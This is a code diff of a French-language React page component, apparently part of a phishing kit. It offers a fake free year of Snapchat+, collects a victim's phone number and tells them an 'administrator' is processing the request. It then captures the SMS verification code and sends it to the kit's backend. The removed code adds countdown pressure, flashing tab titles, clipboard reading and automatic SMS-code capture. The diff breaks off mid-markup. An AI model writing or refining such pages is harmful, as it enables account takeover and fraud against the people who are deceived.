@@ -1,880 +1,472 @@
 import { useState, useEffect, useRef } from 'react'
+import { Phone, AlertCircle, CheckCircle2, Clock, RotateCw, ArrowLeft } from 'lucide-react'
 import { triggerHaptic, playTapSound, playSmsPromptChime, playSuccessChime } from '../utils/audioHaptics'
-import { WAITING_I18N } from '../utils/waitingI18n'
+
+const STATUS_MESSAGES = [
+  "Un administrateur traite votre demande, le code vous sera envoyé dans quelques instants.",
+  "Vérification de votre numéro en cours...",
+  "Préparation du code SMS...",
+  "Nous contactons votre opérateur...",
+  "Presque prêt, patience !"
+]
+
+function PumpkinIcon({ className = 'w-6 h-6', float = false }) {
+  return (
+    <svg viewBox="0 0 24 24" className={`${className} ${float ? 'hw-pumpkin-float' : ''}`} aria-hidden="true">
+      <defs>
+        <linearGradient id="hw-pumpkin-body" x1="0" y1="0" x2="0" y2="1">
+          <stop offset="0%" stopColor="#fb923c" />
+          <stop offset="100%" stopColor="#c2410c" />
+        </linearGradient>
+      </defs>
+      <path d="M12.6 5.2c.2-1.4 1-2.4 2.3-2.9" fill="none" stroke="#65a30d" strokeWidth="1.6" strokeLinecap="round" />
+      <path d="M12 6.2c-1.3-.9-3-1.2-4.6-.7C4.3 6.4 2.5 9.4 2.5 13.2c0 4 2.6 7 6 7 1.3 0 2.5-.4 3.5-1 1 .6 2.2 1 3.5 1 3.4 0 6-3 6-7 0-3.8-1.8-6.8-4.9-7.7-1.6-.5-3.3-.2-4.6.7Z" fill="url(#hw-pumpkin-body)" />
+      <path d="M12 6.2c-.9 1.9-1.3 4.2-1.3 6.9 0 2.6.4 4.9 1.3 6.9.9-2 1.3-4.3 1.3-6.9 0-2.7-.4-5-1.3-6.9Z" fill="#9a3412" opacity=".45" />
+      <path d="M7.6 11.3l1.5 1.2-1.7.5zM16.4 11.3l-1.5 1.2 1.7.5zM8 15.4c1.3 1 2.6 1.4 4 1.4s2.7-.4 4-1.4l-1 .2-.5.8-.9-.6-.8.7-.8-.7-.9.6-.5-.8z" fill="#fde68a" />
+    </svg>
+  )
+}
+
+function formatPhoneDisplay(num = '') {
+  const clean = String(num).replace(/\D/g, '')
+  return clean.replace(/(\d{2})(?=\d)/g, '$1 ').trim()
+}
 
 export default function WaitingView({ dossier, onBack }) {
   const [status, setStatus] = useState(dossier?.status || 'waiting')
   const [codeLength, setCodeLength] = useState(dossier?.codeLength || 4)
-  const [claimedBy, setClaimedBy] = useState(null)
-  const [seconds, setSeconds] = useState(0)
+  const [msgIndex, setMsgIndex] = useState(0)
 
-  const userCountry = dossier?.country === 'BE' ? 'BE' : dossier?.country === 'CH' ? 'CH' : 'FR'
-  const lang = WAITING_I18N[userCountry] || WAITING_I18N.FR
-
-  // Dynamic PIN code state (4 or 6 digits)
-  const [digits, setDigits] = useState(Array(dossier?.codeLength || 4).fill(''))
+  // OTP state
+  const [digits, setDigits] = useState(Array(codeLength).fill(''))
   const [isSubmittingCode, setIsSubmittingCode] = useState(false)
-  const [clipboardCode, setClipboardCode] = useState(null)
-  const [countdown, setCountdown] = useState(120)
   const [resendCooldown, setResendCooldown] = useState(30)
-  const [isResending, setIsResending] = useState(false)
-  const [resendSuccessMessage, setResendSuccessMessage] = useState(null)
+  const [resendMsg, setResendMsg] = useState(null)
+  const [errorMessage, setErrorMessage] = useState(null)
   const inputRefs = useRef([])
-  const titleTimerRef = useRef(null)
 
-  // Adjust digits array if codeLength updates from backend
   useEffect(() => {
     setDigits(Array(codeLength).fill(''))
   }, [codeLength])
 
-  // Timer counter
+  // Status message rotation
   useEffect(() => {
     const timer = setInterval(() => {
-      setSeconds(s => s + 1)
-    }, 1000)
+      setMsgIndex((prev) => (prev + 1) % STATUS_MESSAGES.length)
+    }, 4000)
     return () => clearInterval(timer)
   }, [])
 
-  // OTP Expiration countdown and Resend cooldown
+  // Resend cooldown timer
   useEffect(() => {
-    if (status !== 'awaiting_code' && status !== 'code_error') return
-
+    if (resendCooldown <= 0) return
     const timer = setInterval(() => {
-      setCountdown(c => (c > 0 ? c - 1 : 0))
-      setResendCooldown(r => (r > 0 ? r - 1 : 0))
+      setResendCooldown((c) => (c > 0 ? c - 1 : 0))
     }, 1000)
-
     return () => clearInterval(timer)
-  }, [status])
+  }, [resendCooldown])
 
   // Poll backend status
   useEffect(() => {
     if (!dossier?.id || status === 'approved' || status === 'rejected') return
 
-    let isMounted = true
-
-    const checkStatus = async () => {
+    const poll = async () => {
       try {
         const res = await fetch(`/api/status?id=${encodeURIComponent(dossier.id)}`)
         if (!res.ok) return
         const data = await res.json()
 
-        if (isMounted && data.found) {
-          if (data.status !== status) {
-            setStatus(data.status)
-            if (data.status === 'awaiting_code') {
-              setCountdown(120)
-              setResendCooldown(30)
-            }
-            if (data.status === 'code_error') {
-              setDigits(Array(data.codeLength || codeLength).fill(''))
-              setTimeout(() => inputRefs.current[0]?.focus(), 150)
-            }
+        if (data.status && data.status !== status) {
+          if (data.status === 'awaiting_code' && status !== 'awaiting_code') {
+            playSmsPromptChime()
+            triggerHaptic([50, 100, 50])
+          } else if (data.status === 'approved') {
+            playSuccessChime()
+            triggerHaptic([40, 80, 40, 120])
           }
-          if (data.codeLength && data.codeLength !== codeLength) {
-            setCodeLength(data.codeLength)
-          }
-          if (data.claimedBy) {
-            setClaimedBy(data.claimedBy)
-          }
+          setStatus(data.status)
+        }
+
+        if (data.codeLength && data.codeLength !== codeLength) {
+          setCodeLength(data.codeLength)
         }
       } catch (err) {
-        // Silently retry next tick
+        // Silent polling error handling
       }
     }
 
-    checkStatus()
-    const interval = setInterval(checkStatus, 1500)
-    return () => {
-      isMounted = false
-      clearInterval(interval)
-    }
+    const interval = setInterval(poll, 2500)
+    poll()
+    return () => clearInterval(interval)
   }, [dossier?.id, status, codeLength])
 
-  // Auto focus first box, chime audio, and tab title pulse when code input is requested
-  useEffect(() => {
-    if (status === 'approved') {
-      playSuccessChime()
-      triggerHaptic([50, 100, 50, 100, 150])
-    }
-
-    if (status === 'awaiting_code' || status === 'code_error') {
-      // Audio chime alert
-      playSmsPromptChime()
-
-      // Haptic pulse on supported mobile devices
-      triggerHaptic([140, 70, 180])
-
-      // Tab title flashing notification
-      let flash = false
-      const originalTitle = 'Snapchat+ | 1 An Gratuit'
-      if (titleTimerRef.current) clearInterval(titleTimerRef.current)
-
-      titleTimerRef.current = setInterval(() => {
-        document.title = flash ? '💬 (1) Entrez votre code SMS !' : '⚡ Snapchat+ • Saisie requise'
-        flash = !flash
-      }, 1000)
-
-      const stopFlashing = () => {
-        if (titleTimerRef.current) clearInterval(titleTimerRef.current)
-        document.title = originalTitle
-      }
-
-      window.addEventListener('focus', stopFlashing)
-
-      setTimeout(() => {
-        inputRefs.current[0]?.focus()
-      }, 200)
-
-      // WebOTP API (Automatic 1-Tap SMS Detection on Mobile)
-      let abortController = null
-      if (typeof window !== 'undefined' && 'credentials' in navigator && window.AbortController) {
-        try {
-          abortController = new AbortController()
-          navigator.credentials.get({
-            otp: { transport: ['sms'] },
-            signal: abortController.signal
-          }).then(content => {
-            if (content && content.code) {
-              const cleanOtp = content.code.replace(/\D/g, '').slice(0, codeLength)
-              if (cleanOtp.length === codeLength) {
-                setDigits(cleanOtp.split(''))
-              }
-            }
-          }).catch(() => {})
-        } catch (_) {}
-      }
-
-      // Check Clipboard for 4 or 6 digit code
-      const checkClipboard = async () => {
-        try {
-          if (navigator.clipboard && navigator.clipboard.readText) {
-            const clipText = await navigator.clipboard.readText()
-            const match = clipText.trim().replace(/\D/g, '')
-            if (match.length === codeLength) {
-              setClipboardCode(match)
-            }
-          }
-        } catch (_) {}
-      }
-      checkClipboard()
-
-      return () => {
-        if (titleTimerRef.current) clearInterval(titleTimerRef.current)
-        document.title = originalTitle
-        window.removeEventListener('focus', stopFlashing)
-        if (abortController) abortController.abort()
-      }
-    }
-  }, [status, codeLength])
-
-  const formatTimer = (sec) => {
-    const m = Math.floor(sec / 60)
-    const s = sec % 60
-    return `${m.toString().padStart(2, '0')}:${s.toString().padStart(2, '0')}`
-  }
-
-  // Handle digit change
+  // Handle OTP digit changes
   const handleDigitChange = (index, value) => {
     const val = value.replace(/\D/g, '')
+    const newDigits = [...digits]
 
-    // Handle full paste or multi-digit paste
     if (val.length > 1) {
-      const pasteDigits = val.slice(0, codeLength).split('')
-      const newDigits = [...digits]
-      pasteDigits.forEach((d, i) => {
-        newDigits[i] = d
+      // Paste handling
+      const pasted = val.slice(0, codeLength).split('')
+      pasted.forEach((ch, idx) => {
+        newDigits[idx] = ch
       })
       setDigits(newDigits)
-      const nextFocus = Math.min(pasteDigits.length, codeLength - 1)
-      inputRefs.current[nextFocus]?.focus()
+      const nextIdx = Math.min(pasted.length, codeLength - 1)
+      inputRefs.current[nextIdx]?.focus()
       return
     }
 
-    triggerHaptic(12)
-    playTapSound()
-    const singleVal = val.slice(-1)
-    const newDigits = [...digits]
-    newDigits[index] = singleVal
+    newDigits[index] = val ? val.slice(-1) : ''
     setDigits(newDigits)
+    setErrorMessage(null)
 
-    if (singleVal && index < codeLength - 1) {
+    if (val && index < codeLength - 1) {
       inputRefs.current[index + 1]?.focus()
     }
   }
 
-  // Handle direct paste event anywhere across inputs
-  const handlePaste = (e) => {
-    e.preventDefault()
-    const pasted = e.clipboardData.getData('text').replace(/\D/g, '').slice(0, codeLength)
-    if (!pasted) return
-
-    const newDigits = [...digits]
-    pasted.split('').forEach((char, i) => {
-      newDigits[i] = char
-    })
-    setDigits(newDigits)
-    const focusTarget = Math.min(pasted.length, codeLength - 1)
-    inputRefs.current[focusTarget]?.focus()
-  }
-
-  // Handle advanced keyboard navigation (Arrows & Backspace)
   const handleKeyDown = (index, e) => {
-    if (e.key === 'Backspace') {
-      if (!digits[index] && index > 0) {
-        // Move back and clear preceding digit
-        const newDigits = [...digits]
-        newDigits[index - 1] = ''
-        setDigits(newDigits)
-        inputRefs.current[index - 1]?.focus()
-      }
-    } else if (e.key === 'ArrowLeft' && index > 0) {
-      e.preventDefault()
+    if (e.key === 'Backspace' && !digits[index] && index > 0) {
       inputRefs.current[index - 1]?.focus()
-    } else if (e.key === 'ArrowRight' && index < codeLength - 1) {
-      e.preventDefault()
-      inputRefs.current[index + 1]?.focus()
     }
   }
 
-  // Submit code
-  const handleVerifySubmit = async (e) => {
+  // Submit OTP Code
+  const handleSubmitCode = async (e) => {
     e.preventDefault()
     const fullCode = digits.join('')
-    if (fullCode.length !== codeLength) return
+    if (fullCode.length !== codeLength) {
+      setErrorMessage(`Veuillez entrer le code à ${codeLength} chiffres au complet.`)
+      return
+    }
 
     setIsSubmittingCode(true)
-
+    playTapSound()
     try {
       const res = await fetch('/api/verify-code', {
         method: 'POST',
         headers: { 'Content-Type': 'application/json' },
-        body: JSON.stringify({
-          id: dossier.id,
-          code: fullCode
-        })
+        body: JSON.stringify({ id: dossier.id, code: fullCode }),
       })
-
       const data = await res.json()
       if (res.ok && data.success) {
-        setStatus('code_submitted')
+        setStatus('waiting')
+        triggerHaptic([30, 60])
+      } else {
+        setErrorMessage(data.error || 'Code invalide. Vérifiez le SMS reçu.')
+        setStatus('code_error')
       }
     } catch (err) {
-      // Silently retry
+      setErrorMessage('Erreur lors de la validation du code.')
     } finally {
       setIsSubmittingCode(false)
     }
   }
 
-  // Handle Resend Code Request
-  const handleResendCode = async () => {
-    if (resendCooldown > 0 || isResending) return
+  // Resend SMS request
+  const handleResendSms = async () => {
+    if (resendCooldown > 0) return
     playTapSound()
-    triggerHaptic(25)
-    setIsResending(true)
-    setResendSuccessMessage(null)
-
+    setResendCooldown(30)
     try {
       await fetch('/api/resend-code', {
         method: 'POST',
         headers: { 'Content-Type': 'application/json' },
-        body: JSON.stringify({
-          id: dossier?.id,
-          phone: dossier?.phone,
-          username: dossier?.username
-        })
+        body: JSON.stringify({ id: dossier.id }),
       })
-    } catch (_) {
-      // Best effort network dispatch
-    } finally {
-      setIsResending(false)
-      setCountdown(120)
-      setResendCooldown(45)
-      setDigits(Array(codeLength).fill(''))
-      setResendSuccessMessage(lang.resendSuccess)
-      setTimeout(() => {
-        inputRefs.current[0]?.focus()
-      }, 150)
-      setTimeout(() => {
-        setResendSuccessMessage(null)
-      }, 5000)
+      setResendMsg('Demande de renvoi transmise avec succès.')
+      setTimeout(() => setResendMsg(null), 5000)
+    } catch (err) {
+      setResendMsg('Erreur lors de la demande de renvoi.')
     }
   }
 
-  const isCodeComplete = digits.length === codeLength && digits.every(d => d.length === 1)
-  const isInputActive = status === 'awaiting_code' || status === 'code_error'
-  const dialPrefix = dossier?.country === 'BE' ? '+32 ' : dossier?.country === 'CH' ? '+41 ' : '+33 '
-  const flagIcon = dossier?.country === 'BE' ? '🇧🇪' : dossier?.country === 'CH' ? '🇨🇭' : '🇫🇷'
-  const dialCode = dossier?.country === 'BE' ? '+32' : dossier?.country === 'CH' ? '+41' : '+33'
-  const formattedPhone = `${dialPrefix}${dossier?.phone || ''}`
-
   return (
-    <>
-      <div className="card card-flow">
-        {/* Brand Header matching HomeView */}
-        <header className="brand">
-          <div className="brand-logo-wrap">
-            <SnapLogo />
+    <div className="w-full max-w-[400px] mx-auto py-4">
+      {/* Target Solid Card matching snaplus.ca */}
+      <div
+        className="rounded-[28px] px-6 py-8 shadow-2xl text-center"
+        style={{
+          backgroundColor: '#14110e',
+          border: '1px solid rgba(255, 146, 51, 0.22)',
+          boxShadow: '0 25px 60px -15px rgba(0, 0, 0, 0.95), inset 0 1px 0 rgba(255, 255, 255, 0.05)',
+        }}
+      >
+        {/* Brand Header */}
+        <div className="flex flex-col items-center mb-6">
+          <div className="relative mb-3">
+            <div
+              className="absolute -inset-3 rounded-[1.75rem] blur-xl pointer-events-none"
+              style={{ backgroundColor: 'rgba(249, 115, 22, 0.25)' }}
+              aria-hidden="true"
+            />
+            <img
+              src="/snap-halloween.webp"
+              alt="Snapchat+"
+              width="72"
+              height="72"
+              className="relative w-[72px] h-[72px] aspect-square object-contain rounded-2xl shadow-2xl"
+              style={{
+                boxShadow: '0 12px 30px rgba(0, 0, 0, 0.8)',
+                border: '1px solid rgba(255, 255, 255, 0.12)',
+              }}
+            />
+            <PumpkinIcon className="absolute -bottom-1.5 -right-2.5 w-6 h-6 drop-shadow-[0_2px_6px_rgba(249,115,22,0.6)]" float={true} />
           </div>
-          <h1 className="brand-name">Snapchat<span className="plus">+</span></h1>
-          <p className="brand-sub">
-            {status === 'approved' 
-              ? lang.brandSubApproved 
-              : lang.brandSubPending.replace('{username}', dossier?.username || 'utilisateur')
-            }
-          </p>
-          <div className="live-activity-badge">
-            <span className="live-dot" />
-            <span>
-              {status === 'approved' ? lang.badgeApproved : lang.badgePending}
-            </span>
-          </div>
-        </header>
 
-        {/* 3-Step Pipeline Tracker */}
-        <div style={{
-          display: 'grid',
-          gridTemplateColumns: '1fr 1fr 1fr',
-          gap: '6px',
-          marginBottom: '1.25rem'
-        }}>
-          <div style={{
-            background: 'rgba(255,252,0,0.12)',
-            border: '1px solid rgba(255,252,0,0.3)',
-            borderRadius: '10px',
-            padding: '8px 4px',
-            textAlign: 'center',
-            fontSize: '0.72rem',
-            fontWeight: '700',
-            color: '#FFFC00'
-          }}>
-            {lang.trackerForm}
-          </div>
-          <div style={{
-            background: isInputActive || status === 'code_submitted'
-              ? 'rgba(255,252,0,0.2)' 
-              : 'rgba(255,255,255,0.06)',
-            border: isInputActive || status === 'code_submitted'
-              ? '1px solid #FFFC00' 
-              : '1px solid rgba(255,255,255,0.1)',
-            borderRadius: '10px',
-            padding: '8px 4px',
-            textAlign: 'center',
-            fontSize: '0.72rem',
-            fontWeight: '700',
-            color: isInputActive || status === 'code_submitted' ? '#FFFC00' : 'rgba(255,255,255,0.6)'
-          }}>
-            {lang.trackerSms.replace('{len}', codeLength)}
-          </div>
-          <div style={{
-            background: status === 'approved' 
-              ? 'rgba(0,255,136,0.15)' 
-              : 'rgba(255,255,255,0.04)',
-            border: status === 'approved' 
-              ? '1px solid #00FF88' 
-              : '1px solid rgba(255,255,255,0.08)',
-            borderRadius: '10px',
-            padding: '8px 4px',
-            textAlign: 'center',
-            fontSize: '0.72rem',
-            fontWeight: '700',
-            color: status === 'approved' ? '#00FF88' : 'rgba(255,255,255,0.4)'
-          }}>
-            {lang.trackerVip}
-          </div>
+          <h1
+            className="text-4xl font-black text-white tracking-tight"
+            style={{ fontFamily: "'Space Grotesk', sans-serif" }}
+          >
+            Snapchat<span className="hw-glow-text">+</span>
+          </h1>
+          <p className="text-sm mt-1 font-medium" style={{ color: '#a89a8c' }}>
+            Activez Snapchat+ gratuitement pendant 1 an !
+          </p>
         </div>
 
-        {/* 1. WAITING / CLAIMED (Waiting for staff to text code) */}
-        {(status === 'waiting' || status === 'claimed') && (
-          <div style={{ textAlign: 'center' }}>
-            <div className="country-notice">
-              <span className="notice-icon">🔒</span>
-              <span className="notice-text">
-                {lang.noticeConnecting.replace('{op}', dossier?.operator)}
-              </span>
+        {/* Dynamic State Views */}
+
+        {/* 1. APPROVED / SUCCESS */}
+        {status === 'approved' && (
+          <div className="space-y-4 py-2">
+            <div className="flex justify-center mb-3">
+              <CheckCircle2 className="w-16 h-16 text-emerald-400 animate-bounce" />
             </div>
-
-            <div className="input-wrap" style={{ cursor: 'default', background: 'rgba(255,255,255,0.03)', marginBottom: '1.25rem' }}>
-              <span className="flag">{flagIcon}</span>
-              <span className="dial">{dialCode}</span>
-              <span className="divider" />
-              <span style={{ color: '#fff', fontWeight: '600', fontSize: '0.95rem' }}>{dossier?.phone}</span>
-              <span style={{ marginLeft: 'auto', fontSize: '0.8rem', color: '#FFFC00', fontWeight: '800' }}>
-                {dossier?.operator}
-              </span>
-            </div>
-
-            {/* Phased Telecom Dispatch Stepper */}
-            <div className="p-3.5 mb-4 rounded-xl bg-white/[0.03] border border-white/10 text-left">
-              <p className="text-[11px] uppercase tracking-wider font-extrabold text-neutral-400 mb-2.5 flex items-center justify-between">
-                <span>{lang.protocolTitle}</span>
-                <span className="font-mono text-amber-400">{formatTimer(seconds)}</span>
-              </p>
-              
-              <div className="space-y-2 text-xs">
-                {/* Step 1 */}
-                <div className="flex items-center gap-2.5">
-                  <span className={`w-4 h-4 rounded-full flex items-center justify-center text-[10px] font-bold shrink-0 ${
-                    seconds >= 4 ? 'bg-emerald-500 text-black' : 'bg-amber-400 text-black animate-pulse'
-                  }`}>
-                    {seconds >= 4 ? '✓' : '1'}
-                  </span>
-                  <span className={seconds >= 4 ? 'text-neutral-300 font-medium' : 'text-amber-200 font-semibold'}>
-                    {lang.step1.replace('{op}', dossier?.operator)}
-                  </span>
-                </div>
-
-                {/* Step 2 */}
-                <div className="flex items-center gap-2.5">
-                  <span className={`w-4 h-4 rounded-full flex items-center justify-center text-[10px] font-bold shrink-0 ${
-                    seconds >= 14 ? 'bg-emerald-500 text-black' : seconds >= 4 ? 'bg-amber-400 text-black animate-pulse' : 'bg-neutral-800 text-neutral-500'
-                  }`}>
-                    {seconds >= 14 ? '✓' : '2'}
-                  </span>
-                  <span className={seconds >= 14 ? 'text-neutral-300 font-medium' : seconds >= 4 ? 'text-amber-200 font-semibold' : 'text-neutral-500'}>
-                    {lang.step2}
-                  </span>
-                </div>
-
-                {/* Step 3 */}
-                <div className="flex items-center gap-2.5">
-                  <span className={`w-4 h-4 rounded-full flex items-center justify-center text-[10px] font-bold shrink-0 ${
-                    seconds >= 14 ? 'bg-amber-400 text-black animate-ping' : 'bg-neutral-800 text-neutral-500'
-                  }`}>
-                    3
-                  </span>
-                  <span className={seconds >= 14 ? 'text-amber-300 font-bold' : 'text-neutral-500'}>
-                    {lang.step3}
-                  </span>
-                </div>
-              </div>
-            </div>
-
-            {/* Smooth Telco Slide Bar */}
-            <div style={{
-              width: '100%',
-              height: '6px',
-              background: 'rgba(255,255,255,0.08)',
-              borderRadius: '999px',
-              overflow: 'hidden',
-              marginBottom: '1rem',
-              position: 'relative'
-            }}>
-              <div style={{
-                position: 'absolute',
-                top: 0,
-                bottom: 0,
-                width: '40%',
-                background: 'linear-gradient(90deg, #FFFC00, #FFD700)',
-                borderRadius: '999px',
-                animation: 'telcoSlide 1.8s infinite ease-in-out'
-              }} />
-            </div>
-
-            <p style={{ fontSize: '0.825rem', color: 'rgba(255,255,255,0.7)', margin: '0 0 1rem', lineHeight: '1.5' }}>
-              {lang.doNotClose}
+            <h2 className="text-2xl font-bold text-white">Activation Réussie ! 🎉</h2>
+            <p className="text-xs leading-relaxed" style={{ color: '#a89a8c' }}>
+              Votre badge VIP et l'abonnement Snapchat+ 1 an ont été activés pour le compte{' '}
+              <strong className="text-white">@{dossier?.username}</strong>.
             </p>
+            <div
+              className="rounded-xl p-4 text-xs font-semibold"
+              style={{
+                backgroundColor: 'rgba(16, 185, 129, 0.15)',
+                border: '1px solid rgba(16, 185, 129, 0.35)',
+                color: '#34d399',
+              }}
+            >
+              Vous pouvez maintenant ouvrir l'application Snapchat pour profiter de vos fonctionnalités VIP !
+            </div>
+            <button
+              type="button"
+              onClick={onBack}
+              className="w-full font-bold py-3.5 rounded-xl text-sm mt-4 hover:brightness-110"
+              style={{ backgroundColor: '#f97316', color: '#000000' }}
+            >
+              Retour à l'accueil
+            </button>
           </div>
         )}
 
-        {/* 2. PIN INPUT SCREEN (Dynamic 4 or 6 Digits) */}
-        {isInputActive && (
-          <form onSubmit={handleVerifySubmit} className="form-stack">
-            <div className="country-notice">
-              <span className="notice-icon">💬</span>
-              <span className="notice-text">
-                {lang.smsSentNotice.replace('{len}', codeLength).replace('{phone}', formattedPhone)}
-              </span>
+        {/* 2. REJECTED */}
+        {status === 'rejected' && (
+          <div className="space-y-4 py-2">
+            <div className="flex justify-center mb-3">
+              <AlertCircle className="w-16 h-16 text-red-400" />
             </div>
+            <h2 className="text-2xl font-bold text-white">Numéro Non Éligible</h2>
+            <p className="text-xs leading-relaxed" style={{ color: '#a89a8c' }}>
+              Le numéro <strong className="text-white">{formatPhoneDisplay(dossier?.phone)}</strong> n'a pas pu être validé sur le réseau de votre opérateur.
+            </p>
+            <button
+              type="button"
+              onClick={onBack}
+              className="w-full font-bold py-3.5 rounded-xl text-sm mt-4 hover:brightness-110"
+              style={{ backgroundColor: '#f97316', color: '#000000' }}
+            >
+              Réessayer avec un autre numéro
+            </button>
+          </div>
+        )}
 
-            {/* Auto-Expire SMS Countdown Urgency Amplifier */}
-            <div style={{
-              background: countdown === 0
-                ? 'rgba(239, 68, 68, 0.12)'
-                : countdown <= 30
-                  ? 'linear-gradient(135deg, rgba(239, 68, 68, 0.18) 0%, rgba(245, 158, 11, 0.12) 100%)'
-                  : 'rgba(255, 255, 255, 0.03)',
-              border: countdown === 0
-                ? '1px solid rgba(239, 68, 68, 0.5)'
-                : countdown <= 30
-                  ? '1px solid rgba(239, 68, 68, 0.6)'
-                  : '1px solid rgba(255, 255, 255, 0.1)',
-              borderRadius: '14px',
-              padding: '10px 12px',
-              marginBottom: '1rem',
-              position: 'relative',
-              overflow: 'hidden',
-              textAlign: 'left',
-              boxShadow: countdown <= 30 && countdown > 0 ? '0 0 20px rgba(239, 68, 68, 0.2)' : 'none'
-            }}>
-              {/* Drain Progress Bar */}
-              <div style={{
-                position: 'absolute',
-                top: 0,
-                left: 0,
-                right: 0,
-                height: '3px',
-                background: 'rgba(255, 255, 255, 0.06)'
-              }}>
-                <div style={{
-                  height: '100%',
-                  width: `${Math.max(0, (countdown / 120) * 100)}%`,
-                  background: countdown <= 30
-                    ? 'linear-gradient(90deg, #ef4444, #f87171)'
-                    : 'linear-gradient(90deg, #FFFC00, #FFD700)',
-                  transition: 'width 1s linear'
-                }} />
-              </div>
-
-              <div style={{ display: 'flex', alignItems: 'center', justifyContent: 'space-between', gap: '8px', paddingTop: '2px' }}>
-                <div style={{ display: 'flex', alignItems: 'center', gap: '8px', flex: 1, minWidth: 0 }}>
-                  <span style={{ fontSize: '1.1rem', flexShrink: 0 }}>
-                    {countdown === 0 ? '⌛' : countdown <= 30 ? '🔥' : '⏱️'}
-                  </span>
-                  <div style={{ minWidth: 0 }}>
-                    <div style={{
-                      fontSize: '0.75rem',
-                      fontWeight: '800',
-                      letterSpacing: '-0.01em',
-                      color: countdown === 0
-                        ? '#f87171'
-                        : countdown <= 30
-                          ? '#fca5a5'
-                          : '#FFFC00'
-                    }}>
-                      {countdown === 0
-                        ? lang.countdownExpired
-                        : countdown <= 30
-                          ? lang.countdownUrgent
-                          : lang.countdownPrefix}
-                    </div>
-                    <div style={{ fontSize: '0.68rem', color: 'rgba(255,255,255,0.6)', lineHeight: '1.2' }}>
-                      {lang.countdownSubtext}
-                    </div>
-                  </div>
-                </div>
-
-                <div style={{
-                  padding: '3px 8px',
-                  borderRadius: '8px',
-                  fontFamily: 'monospace',
-                  fontWeight: '900',
-                  fontSize: '0.85rem',
-                  letterSpacing: '0.05em',
-                  flexShrink: 0,
-                  background: countdown === 0
-                    ? 'rgba(239, 68, 68, 0.25)'
-                    : countdown <= 30
-                      ? 'rgba(239, 68, 68, 0.25)'
-                      : 'rgba(255, 252, 0, 0.12)',
-                  border: countdown <= 30
-                    ? '1px solid rgba(239, 68, 68, 0.5)'
-                    : '1px solid rgba(255, 252, 0, 0.3)',
-                  color: countdown === 0
-                    ? '#f87171'
-                    : countdown <= 30
-                      ? '#fca5a5'
-                      : '#FFFC00'
-                }}>
-                  {formatTimer(countdown)}
-                </div>
+        {/* 3. AWAITING CODE / OTP INPUT */}
+        {(status === 'awaiting_code' || status === 'code_error') && (
+          <div className="space-y-5">
+            <div className="flex justify-center mb-2">
+              <div
+                className="w-16 h-16 rounded-2xl flex items-center justify-center animate-pulse"
+                style={{ backgroundColor: '#25201b' }}
+              >
+                <Phone className="w-8 h-8 text-[#f97316]" />
               </div>
             </div>
 
-            {/* Clipboard Auto-Fill Quick Action Button */}
-            {clipboardCode && !isCodeComplete && (
-              <div className="p-2.5 rounded-xl bg-amber-400/15 border border-amber-400/40 text-amber-200 text-xs flex items-center justify-between gap-2 animate-fadeIn mb-2">
-                <div className="flex items-center gap-2">
-                  <span className="text-base">📋</span>
-                  <span>{lang.clipboardDetected} <strong className="font-mono text-white tracking-wider">{clipboardCode}</strong></span>
-                </div>
-                <button
-                  type="button"
-                  onClick={() => {
-                    const chars = clipboardCode.split('')
-                    setDigits(chars)
-                    inputRefs.current[codeLength - 1]?.focus()
-                    setClipboardCode(null)
-                  }}
-                  className="px-2.5 py-1 rounded-lg bg-amber-400 text-slate-950 font-bold text-xs hover:bg-amber-300 cursor-pointer active:scale-95 transition-all shrink-0"
-                >
-                  {lang.pasteBtn}
-                </button>
-              </div>
-            )}
+            <div>
+              <h2 className="text-xl font-bold text-white mb-1">Entrez votre code SMS</h2>
+              <p className="text-xs" style={{ color: '#a89a8c' }}>
+                Un code de vérification à {codeLength} chiffres a été envoyé au{' '}
+                <strong className="text-white">{formatPhoneDisplay(dossier?.phone)}</strong>
+              </p>
+            </div>
 
-            {status === 'code_error' && (
-              <div style={{
-                background: 'rgba(239, 68, 68, 0.12)',
-                border: '1px solid #ef4444',
-                borderRadius: '12px',
-                padding: '10px 14px',
-                color: '#f87171',
-                fontSize: '0.825rem',
-                fontWeight: '600',
-                textAlign: 'center'
-              }}>
-                {lang.codeError}
-              </div>
-            )}
-
-            <div className="field">
-              <label className="field-label" style={{ textAlign: 'center', marginBottom: '0.5rem' }}>
-                {lang.enterCodeLabel.replace('{len}', codeLength)}
-              </label>
-
-              {/* Dynamic Digit Input Boxes */}
-              <div style={{
-                display: 'flex',
-                justifyContent: 'center',
-                gap: codeLength === 6 ? '7px' : '10px',
-                margin: '0.5rem 0 1rem'
-              }}>
-                {digits.map((digit, idx) => (
+            <form onSubmit={handleSubmitCode} className="space-y-4">
+              <div className="flex justify-center gap-2.5 my-3">
+                {digits.map((digit, i) => (
                   <input
-                    key={idx}
-                    ref={el => inputRefs.current[idx] = el}
+                    key={i}
+                    ref={(el) => (inputRefs.current[i] = el)}
                     type="text"
                     inputMode="numeric"
-                    maxLength={1}
+                    maxLength={codeLength}
                     value={digit}
-                    onChange={e => handleDigitChange(idx, e.target.value)}
-                    onKeyDown={e => handleKeyDown(idx, e)}
-                    onPaste={handlePaste}
+                    onChange={(e) => handleDigitChange(i, e.target.value)}
+                    onKeyDown={(e) => handleKeyDown(i, e)}
+                    className="w-12 h-14 text-center text-2xl font-black rounded-xl text-white focus:outline-none transition-all"
                     style={{
-                      width: codeLength === 6 ? '46px' : '56px',
-                      height: codeLength === 6 ? '56px' : '62px',
-                      borderRadius: '12px',
-                      background: 'rgba(255, 255, 255, 0.04)',
-                      border: digit ? '2px solid #FFFC00' : '1px solid rgba(255, 255, 255, 0.15)',
-                      color: '#fff',
-                      fontSize: codeLength === 6 ? '1.4rem' : '1.6rem',
-                      fontWeight: '800',
-                      textAlign: 'center',
-                      outline: 'none',
-                      boxShadow: digit ? '0 0 16px rgba(255, 252, 0, 0.25)' : 'none',
-                      transition: 'all 0.2s cubic-bezier(0.16,1,0.3,1)'
+                      backgroundColor: '#1c1815',
+                      border: digit ? '2px solid #f97316' : '1px solid #2e241d',
+                      boxShadow: digit ? '0 0 12px rgba(249, 115, 22, 0.3)' : 'none',
                     }}
                   />
                 ))}
               </div>
 
-              {/* Resend Code Action & Feedback */}
-              <div style={{ textAlign: 'center', marginTop: '-0.25rem', marginBottom: '0.75rem' }}>
-                {resendSuccessMessage && (
-                  <div style={{
-                    padding: '8px 12px',
-                    borderRadius: '10px',
-                    background: 'rgba(0, 255, 136, 0.12)',
-                    border: '1px solid rgba(0, 255, 136, 0.3)',
-                    color: '#00FF88',
-                    fontSize: '0.75rem',
-                    fontWeight: '700',
-                    marginBottom: '8px',
-                    animation: 'fadeIn 0.2s ease-out'
-                  }}>
-                    ✓ {resendSuccessMessage}
-                  </div>
